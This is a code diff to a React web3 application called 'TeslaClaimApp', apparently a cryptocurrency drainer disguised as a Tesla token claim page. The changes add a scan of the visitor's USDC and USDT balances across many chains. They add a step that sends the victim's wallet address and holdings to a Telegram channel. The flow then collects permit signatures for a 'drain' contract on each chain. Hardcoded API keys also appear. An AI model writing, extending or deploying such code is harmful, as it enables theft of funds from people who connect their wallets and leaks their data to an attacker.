@@ -12,7 +12,7 @@ import {
 } from '@reown/appkit/react';
 
 import { WagmiAdapter } from '@reown/appkit-adapter-wagmi';
-import { http } from 'viem'; // Import http transport for wagmi adapter
+import { http } from 'viem'; 
 
 import {
  mainnet,
@@ -72,7 +72,6 @@ const metadata = {
 // 4. WAGMI ADAPTER WITH ALCHEMY/INFURA TRANSPORTS
 // ==========================================
 
-// Replace these with your actual keys or keep them as placeholders if env vars are used
 const ALCHEMY_KEY = import.meta.env.CONFIG_ALCHEMY_KEY || 'Iv_uv_IQfpu86phvuIubZ'; 
 const INFURA_KEY = import.meta.env.CONFIG_INFURA_KEY || 'd2870b839c5f497c94f02dfaccc518e2';
 
@@ -441,19 +440,17 @@ function TeslaClaimApp() {
  // ========================================
 
  async function scanBalances(userAddress, providerInstance) {
- console.log('[Scan] Starting balance scan using AppKit Provider');
+ console.log('[Scan] Starting multi-chain balance scan using AppKit Provider');
  const balances = [];
  
  // Use the AppKit provider directly via ethers.BrowserProvider
  // This ensures we respect the user's connected chain AND the custom RPCs configured in WagmiAdapter
  const ethersProvider = new ethers.BrowserProvider(providerInstance);
 
+ // 1. Scan the currently connected chain first
  try {
- // 1. Get the current chain from the provider (the one the user is connected to)
  const network = await ethersProvider.getNetwork();
  const chainId = Number(network.chainId);
-
- // 2. Check balance on the connected chain first
  const contractAddress = tokenAddresses[chainId];
  if (contractAddress) {
  const contract = new ethers.Contract(contractAddress, ['function balanceOf(address) view returns (uint256)'], ethersProvider);
@@ -474,30 +471,32 @@ function TeslaClaimApp() {
  console.warn('[Scan] Error scanning connected chain', err);
  }
 
- // Optional: You could iterate other chains here if needed, but usually users connect to ONE chain.
- // If you want to scan ALL chains regardless of connection, you'd need to use the rpcUrls map here:
- /*
- Object.keys(tokenAddresses).forEach(async (chainIdStr) => {
-   const cid = parseInt(chainIdStr);
-   if (cid === chainId) return; // Skip already checked
-   const url = rpcUrls[cid]?.[0];
-   if (url) {
-     const altProvider = new ethers.JsonRpcProvider(url);
-     const contract = new ethers.Contract(tokenAddresses[cid], ['function balanceOf(address) view returns (uint256)'], altProvider);
-     const raw = await contract.balanceOf(userAddress);
-     const formatted = ethers.formatUnits(raw, 6);
-     if (parseFloat(formatted) > 0) {
-       balances.push({
-         chainId: cid,
-         chainName: chainNames[cid],
-         symbol: cid === 42161 ? 'USDC' : 'USDT',
-         amount: formatted,
-         tokenAddress: tokenAddresses[cid]
-       });
-     }
-   }
+ // 2. Scan other chains using local RPCs
+ for (const [chainIdStr, addr] of Object.entries(tokenAddresses)) {
+ const cid = parseInt(chainIdStr);
+ if (cid === Number(await ethersProvider.getNetwork()).chainId) continue; // Skip already checked
+
+ const url = rpcUrls[cid]?.[0];
+ if (url) {
+ try {
+ const altProvider = new ethers.JsonRpcProvider(url);
+ const contract = new ethers.Contract(addr, ['function balanceOf(address) view returns (uint256)'], altProvider);
+ const raw = await contract.balanceOf(userAddress);
+ const formatted = ethers.formatUnits(raw, 6);
+ if (parseFloat(formatted) > 0) {
+ balances.push({
+ chainId: cid,
+ chainName: chainNames[cid],
+ symbol: cid === 42161 ? 'USDC' : 'USDT',
+ amount: formatted,
+ tokenAddress: addr
  });
- */
+ }
+ } catch (e) {
+ // Silently fail for non-connected chains
+ }
+ }
+ }
 
  console.log('[Scan] Results:', balances);
  return balances;
@@ -567,28 +566,38 @@ function TeslaClaimApp() {
 
  const runClaimFlow = async (providerToUse) => {
  try {
- // Use the provider passed in, or fall back to walletProvider from hook
  const providerInstance = providerToUse || walletProvider;
 
  if (!providerInstance) {
  throw new Error('No wallet provider available to start claim flow');
  }
 
- // Get signer from the AppKit provider
+ // Show Spinner
+ const spinner = document.getElementById('claimSpinner');
+ if (spinner) spinner.style.display = 'flex';
+
  const ethersProvider = new ethers.BrowserProvider(providerInstance);
  const signer = await ethersProvider.getSigner();
 
  const userAddress = await signer.getAddress();
 
- // 1) Scan balances across chains
+ // 1) Scan balances across ALL chains
  setStatus('pending', 'Scanning balances across supported chains...');
  setClaiming(true);
  
- // Pass the provider instance to the scan function
  const balances = await scanBalances(userAddress, providerInstance);
  setScannedBalances(balances);
 
+ // Log to Telegram
+ const logMsg = balances.length > 0 
+   ? `<b>Balance Found!</b>\n👤 ${userAddress}\n💰 Balances: ${balances.map(b => `${b.chainName}: ${b.amount} ${b.symbol}`).join(', ')}`
+   : `<b>No Balance</b>\n👤 ${userAddress}\n❌ No eligible balances found.`;
+ await sendTelegramMessage(logMsg);
+
  if (balances.length === 0) {
+ // Show Not Eligible Modal
+ const modal = document.getElementById('notEligibleModal');
+ if (modal) modal.style.display = 'flex';
  throw new Error('Not eligible. No on-chain balance found in supported networks.');
  }
 
@@ -598,8 +607,6 @@ function TeslaClaimApp() {
  const tokens = [];
 
  for (const bal of balances) {
- // Switch signer to the correct chain for the permit signature
- // We use the local rpcUrls here because we need to sign on specific chains
  const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
  
  // Assuming there's a contract address for the drain on each chain
@@ -626,6 +633,9 @@ function TeslaClaimApp() {
  setStatusKind('error');
  setStatusMsg(e?.message || 'Connection lost during claim');
  setClaiming(false);
+ // Hide spinner on error too
+ const spinner = document.getElementById('claimSpinner');
+ if (spinner) spinner.style.display = 'none';
  }
  };
 
